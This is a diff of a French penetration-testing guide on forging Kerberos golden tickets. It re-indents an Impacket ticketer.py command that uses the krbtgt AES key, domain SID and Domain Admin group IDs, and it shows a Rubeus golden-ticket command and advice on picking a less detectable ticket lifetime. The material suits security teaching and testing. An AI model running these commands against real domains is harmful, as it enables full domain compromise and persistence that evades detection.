@@ -46,8 +46,8 @@ Rubeus.exe golden /aes256:<krbtgt_aes256> /user:<username> /ldap /printcmd /nowr
 Depuis Linux, les versions récentes d’Impacket prennent également en charge l’ajout des nouvelles structures PAC et la définition d’une période de validité réaliste :
 ```bash
 python3 ticketer.py -aesKey <krbtgt_aes256> -domain-sid <DOMAIN_SID> -domain <DOMAIN> \
--user-id 500 -groups 512,513,518,519 -duration 10 \
--extra-pac administrator
+  -user-id 500 -groups 512,513,518,519 -duration 10 \
+  -extra-pac administrator
 ```
 - `-duration` est exprimé en **heures**. La valeur par défaut est de **10 ans**, ce qui est bruyant.
 - `-extra-pac` ajoute les informations PAC `UPN_DNS` plus récentes.
